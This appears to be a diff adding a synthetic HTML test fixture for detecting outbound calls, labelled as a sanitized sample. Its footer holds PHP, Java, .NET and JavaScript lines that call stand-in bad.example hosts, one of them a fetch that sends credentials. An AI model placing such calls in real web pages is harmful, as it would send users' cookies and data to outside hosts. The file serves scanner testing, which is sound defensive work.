@@ -1,0 +1,20 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#146)</title></head>
+<body>
+<footer>
+  <?php
+  Http::acceptJson()->get("https://m146-acceptjson-get.bad.example/g");
+  Http::acceptJson()->post("https://m146-acceptjson-post.bad.example/o");
+  ?>
+  // Java leftover
+  URL u = new URL("https://m146-newurl.bad.example/u");
+  // .NET leftovers
+  await client.PostAsXmlAsync("https://m146-postasxmlasync.bad.example/x", body);
+  <script>
+  fetch("https://m146-cred-include.bad.example/i", {credentials: "include"});
+  fetch("https://m146-cred-same.bad.example/s", {credentials: 'same-origin'});
+  </script>
+</footer>
+</body>
+</html>
